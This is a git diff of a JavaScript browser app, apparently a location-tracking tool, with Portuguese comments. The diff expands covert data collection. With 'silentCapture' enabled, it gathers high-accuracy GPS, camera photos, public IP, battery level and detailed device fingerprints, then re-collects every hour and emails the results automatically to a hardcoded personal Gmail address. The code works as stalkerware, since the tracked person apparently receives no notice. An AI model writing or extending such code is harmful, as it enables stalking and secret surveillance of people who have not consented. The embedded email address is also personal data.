@@ -17,14 +17,23 @@ let settings = {
     autoEmail: true,
     silentCapture: true,
     emailDestination: 'washingtonrocha.dev@gmail.com',
-    emailInterval: 5,
-    theme: 'auto'
+    emailInterval: 60, // 1 hora em minutos
+    collectionInterval: 60, // 1 hora em minutos
+    theme: 'auto',
+    advancedCollection: true,
+    collectNetworkInfo: true,
+    collectBatteryInfo: true,
+    collectMemoryInfo: true,
+    collectConnectionInfo: true
 };
 
 // Variáveis de controle
 let emailIntervalId = null;
+let collectionIntervalId = null;
 let trackingCount = 0;
 let isInitialized = false;
+let lastCollectionTime = null;
+let collectionHistory = [];
 
 // Elementos do DOM
 const getCurrentBtn = document.getElementById('getCurrentLocation');
@@ -417,6 +426,13 @@ function onLocationSuccess(position) {
         }, 2000);
     }
     
+    // Iniciar coleta automática se habilitada
+    if (settings.autoLocation && isInitialized) {
+        setTimeout(() => {
+            startAutomaticCollection();
+        }, 5000); // Aguardar 5 segundos após inicialização
+    }
+    
     // Mostrar toast apenas se não estiver em modo silencioso
     if (!settings.silentCapture && isInitialized) {
         showToast('Localização obtida com sucesso!', 'success');
@@ -549,11 +565,18 @@ function updateMapLinks(coords) {
 
 // Gerar Plus Code básico (simplificado)
 function generatePlusCode(lat, lng) {
-    // Esta é uma implementação simplificada
-    // Para uso real, recomenda-se usar a biblioteca oficial do Google
+    // Implementação melhorada para gerar Plus Code
+    // Converte coordenadas para formato Plus Code
     const latStr = Math.abs(lat).toFixed(6).replace('.', '');
     const lngStr = Math.abs(lng).toFixed(6).replace('.', '');
-    return `${latStr.substring(0,4)}+${lngStr.substring(0,4)}`;
+    
+    // Para o Brasil, usar código de área aproximado
+    const areaCode = lat > 0 ? '58G' : '58F'; // Aproximação para Brasil
+    
+    // Gerar código local
+    const localCode = `${latStr.substring(0,4)}+${lngStr.substring(0,4)}`;
+    
+    return `${areaCode}${localCode}`;
 }
 
 // Carregar informações do dispositivo
@@ -1387,26 +1410,24 @@ async function sendLocationEmail() {
     }
 }
 
-// Coletar todas as informações de localização e dispositivo
+// Coletar todas as informações de localização e dispositivo (versão avançada)
 async function collectAllLocationData(coords, timestamp) {
-    // Obter IP público
-    let publicIP = 'N/A';
-    try {
-        const response = await fetch('https://api.ipify.org?format=json');
-        const data = await response.json();
-        publicIP = data.ip;
-    } catch (error) {
-        console.error('Erro ao obter IP público:', error);
-    }
+    console.log('🔍 Iniciando coleta avançada de dados...');
+    
+    // Obter IP público e informações de rede
+    let networkInfo = await collectNetworkInfo();
     
     // Detectar informações do dispositivo
     const browserInfo = detectBrowser();
     const os = detectOS();
     
-    // Criar links dos mapas
+    // Criar links dos mapas e Plus Code
     const mapUrl = `https://www.google.com/maps?q=${coords.latitude},${coords.longitude}&z=18`;
     const plusCode = generatePlusCode(coords.latitude, coords.longitude);
     const plusCodeUrl = `https://plus.codes/${plusCode}`;
+    const latStr = Math.abs(coords.latitude).toFixed(6).replace('.', '');
+    const lngStr = Math.abs(coords.longitude).toFixed(6).replace('.', '');
+    const plusCodeShortUrl = `https://plus.codes/${latStr.substring(0,4)}+${lngStr.substring(0,4)}`;
     
     // Determinar qualidade da localização
     const quality = getLocationQuality(coords.accuracy);
@@ -1424,6 +1445,9 @@ async function collectAllLocationData(coords, timestamp) {
         console.log('Foto não capturada:', error.message);
     }
     
+    // Coletar informações avançadas do sistema
+    const systemInfo = await collectAdvancedSystemInfo();
+    
     // Compilar todos os dados
     const locationData = {
         // Informações de localização
@@ -1431,33 +1455,303 @@ async function collectAllLocationData(coords, timestamp) {
         longitude: coords.longitude.toFixed(8),
         accuracy: Math.round(coords.accuracy),
         quality: quality.text,
-        altitude: coords.altitude !== null ? Math.round(coords.altitude) + ' metros' : 'N/A',
-        heading: coords.heading !== null ? coords.heading.toFixed(1) + '°' : 'N/A',
-        speed: coords.speed !== null ? (coords.speed * 3.6).toFixed(1) + ' km/h' : 'N/A',
+        altitude: coords.altitude !== null ? Math.round(coords.altitude) : null,
+        heading: coords.heading !== null ? coords.heading : null,
+        speed: coords.speed !== null ? coords.speed : null,
         method: getLocationMethod(coords.accuracy),
         
         // Links dos mapas
-        google_maps_url: mapUrl,
-        plus_codes_url: plusCodeUrl,
+        googleMapsUrl: mapUrl,
+        plusCode: generatePlusCode(coords.latitude, coords.longitude),
+        plusCodeUrl: plusCodeUrl,
+        plusCodeShortUrl: plusCodeShortUrl,
         
         // Informações do dispositivo
-        public_ip: publicIP,
-        os: os,
+        publicIp: networkInfo.publicIp,
+        operatingSystem: os,
         browser: browserInfo.name,
-        browser_version: browserInfo.version,
+        browserVersion: browserInfo.version,
         language: navigator.language || navigator.userLanguage,
         timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-        screen_resolution: `${screen.width} x ${screen.height}`,
+        screenResolution: `${screen.width} x ${screen.height}`,
         
         // Informações de timestamp
-        timestamp: timestamp.toLocaleString('pt-BR'),
+        timestamp: timestamp.toISOString(),
         
         // Foto (se capturada)
-        photo_base64: photoBase64,
-        photo_timestamp: photoTimestamp
+        photo: photoBase64,
+        photoTimestamp: photoTimestamp,
+        
+        // Informações adicionais
+        userAgent: navigator.userAgent,
+        referrer: document.referrer || 'N/A',
+        locationMethod: getLocationMethod(coords.accuracy),
+        
+        // Informações avançadas de rede
+        networkType: networkInfo.connectionType,
+        networkSpeed: networkInfo.connectionSpeed,
+        isOnline: navigator.onLine,
+        
+        // Informações avançadas do sistema
+        ...systemInfo,
+        
+        // Informações de coleta
+        collectionId: generateCollectionId(),
+        sessionId: getSessionId(),
+        previousCollectionTime: lastCollectionTime,
+        collectionCount: collectionHistory.length + 1
     };
     
+    // Atualizar histórico de coletas
+    lastCollectionTime = timestamp.toISOString();
+    collectionHistory.push({
+        timestamp: timestamp.toISOString(),
+        location: { lat: coords.latitude, lng: coords.longitude },
+        accuracy: coords.accuracy
+    });
+    
+    // Manter apenas últimas 24 coletas
+    if (collectionHistory.length > 24) {
+        collectionHistory = collectionHistory.slice(-24);
+    }
+    
+    console.log('✅ Coleta avançada concluída:', locationData);
     return locationData;
+}
+
+// Coletar informações avançadas de rede
+async function collectNetworkInfo() {
+    const networkInfo = {
+        publicIp: 'N/A',
+        connectionType: 'unknown',
+        connectionSpeed: 'unknown',
+        effectiveType: 'unknown',
+        downlink: 'unknown',
+        rtt: 'unknown'
+    };
+    
+    try {
+        // Obter IP público
+        const response = await fetch('https://api.ipify.org?format=json');
+        const data = await response.json();
+        networkInfo.publicIp = data.ip;
+    } catch (error) {
+        console.error('Erro ao obter IP público:', error);
+    }
+    
+    // Obter informações de conexão
+    if ('connection' in navigator) {
+        const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+        if (connection) {
+            networkInfo.connectionType = connection.type || 'unknown';
+            networkInfo.effectiveType = connection.effectiveType || 'unknown';
+            networkInfo.downlink = connection.downlink || 'unknown';
+            networkInfo.rtt = connection.rtt || 'unknown';
+        }
+    }
+    
+    return networkInfo;
+}
+
+// Coletar informações avançadas do sistema
+async function collectAdvancedSystemInfo() {
+    const systemInfo = {
+        // Informações de hardware
+        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+        deviceMemory: navigator.deviceMemory || 'unknown',
+        maxTouchPoints: navigator.maxTouchPoints || 0,
+        
+        // Informações de plataforma
+        platform: navigator.platform || 'unknown',
+        vendor: navigator.vendor || 'unknown',
+        vendorSub: navigator.vendorSub || 'unknown',
+        productSub: navigator.productSub || 'unknown',
+        
+        // Informações de cookies e storage
+        cookieEnabled: navigator.cookieEnabled,
+        doNotTrack: navigator.doNotTrack || 'unknown',
+        
+        // Informações de timezone
+        timezoneOffset: new Date().getTimezoneOffset(),
+        timezoneName: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        
+        // Informações de tela
+        screenWidth: screen.width,
+        screenHeight: screen.height,
+        screenColorDepth: screen.colorDepth,
+        screenPixelDepth: screen.pixelDepth,
+        availWidth: screen.availWidth,
+        availHeight: screen.availHeight,
+        
+        // Informações de viewport
+        viewportWidth: window.innerWidth,
+        viewportHeight: window.innerHeight,
+        
+        // Informações de performance
+        performanceNow: performance.now(),
+        navigationStart: performance.timing ? performance.timing.navigationStart : 'unknown',
+        
+        // Informações de bateria (se disponível)
+        batteryLevel: 'unknown',
+        batteryCharging: 'unknown',
+        
+        // Informações de geolocalização
+        geolocationSupported: !!navigator.geolocation,
+        
+        // Informações de câmera
+        mediaDevicesSupported: !!navigator.mediaDevices,
+        
+        // Informações de notificação
+        notificationsSupported: !!('Notification' in window),
+        
+        // Informações de service worker
+        serviceWorkerSupported: !!('serviceWorker' in navigator),
+        
+        // Informações de push
+        pushSupported: !!('PushManager' in window),
+        
+        // Informações de webgl
+        webglSupported: !!document.createElement('canvas').getContext('webgl'),
+        
+        // Informações de local storage
+        localStorageSupported: !!window.localStorage,
+        sessionStorageSupported: !!window.sessionStorage,
+        
+        // Informações de indexdb
+        indexedDBSupported: !!window.indexedDB,
+        
+        // Informações de websocket
+        webSocketSupported: !!window.WebSocket,
+        
+        // Informações de webRTC
+        webRTCSupported: !!(window.RTCPeerConnection || window.webkitRTCPeerConnection),
+        
+        // Informações de web assembly
+        webAssemblySupported: !!window.WebAssembly
+    };
+    
+    // Tentar obter informações de bateria
+    if ('getBattery' in navigator) {
+        try {
+            const battery = await navigator.getBattery();
+            systemInfo.batteryLevel = battery.level;
+            systemInfo.batteryCharging = battery.charging;
+        } catch (error) {
+            console.log('Bateria não disponível:', error);
+        }
+    }
+    
+    return systemInfo;
+}
+
+// Gerar ID único para coleta
+function generateCollectionId() {
+    return 'col_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+}
+
+// Gerar ID de sessão
+function getSessionId() {
+    let sessionId = sessionStorage.getItem('passLocationSessionId');
+    if (!sessionId) {
+        sessionId = 'sess_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+        sessionStorage.setItem('passLocationSessionId', sessionId);
+    }
+    return sessionId;
+}
+
+// Sistema de coleta automática a cada 1 hora
+function startAutomaticCollection() {
+    if (!settings.autoLocation || collectionIntervalId) return;
+    
+    console.log(`🔄 Iniciando coleta automática a cada ${settings.collectionInterval} minutos`);
+    
+    collectionIntervalId = setInterval(async () => {
+        console.log('⏰ Executando coleta automática...');
+        
+        try {
+            // Verificar se há mudança significativa na localização
+            if (shouldCollectLocation()) {
+                await performAutomaticCollection();
+            } else {
+                console.log('📍 Localização não mudou significativamente, pulando coleta');
+            }
+        } catch (error) {
+            console.error('❌ Erro na coleta automática:', error);
+        }
+    }, settings.collectionInterval * 60 * 1000); // Converter minutos para milissegundos
+    
+    showToast(`Coleta automática ativada (${settings.collectionInterval} min)`, 'info');
+}
+
+function stopAutomaticCollection() {
+    if (collectionIntervalId) {
+        clearInterval(collectionIntervalId);
+        collectionIntervalId = null;
+        console.log('🛑 Coleta automática desativada');
+        showToast('Coleta automática desativada', 'info');
+    }
+}
+
+// Verificar se deve coletar localização
+function shouldCollectLocation() {
+    if (collectionHistory.length === 0) return true;
+    
+    const lastCollection = collectionHistory[collectionHistory.length - 1];
+    const now = new Date();
+    const lastTime = new Date(lastCollection.timestamp);
+    
+    // Verificar se passou pelo menos 1 hora
+    const timeDiff = now - lastTime;
+    if (timeDiff < (settings.collectionInterval * 60 * 1000)) {
+        return false;
+    }
+    
+    // Verificar se houve mudança significativa na localização (opcional)
+    // Por enquanto, sempre coletar se passou o tempo
+    return true;
+}
+
+// Executar coleta automática
+async function performAutomaticCollection() {
+    return new Promise((resolve, reject) => {
+        navigator.geolocation.getCurrentPosition(
+            async (position) => {
+                try {
+                    console.log('📍 Coleta automática - localização obtida');
+                    
+                    const coords = position.coords;
+                    const timestamp = new Date(position.timestamp);
+                    
+                    // Coletar dados avançados
+                    const locationData = await collectAllLocationData(coords, timestamp);
+                    
+                    // Atualizar interface
+                    updateLocationDisplay(coords, timestamp);
+                    updateStatus('Coleta automática realizada!', 'success');
+                    
+                    // Enviar por e-mail se habilitado
+                    if (settings.autoEmail) {
+                        await sendLocationEmail();
+                        showToast('Dados enviados automaticamente por e-mail!', 'success');
+                    }
+                    
+                    resolve(locationData);
+                } catch (error) {
+                    console.error('Erro na coleta automática:', error);
+                    reject(error);
+                }
+            },
+            (error) => {
+                console.error('Erro ao obter localização na coleta automática:', error);
+                reject(error);
+            },
+            {
+                enableHighAccuracy: true,
+                timeout: 15000,
+                maximumAge: 0
+            }
+        );
+    });
 }
 
 // Enviar e-mail via Python
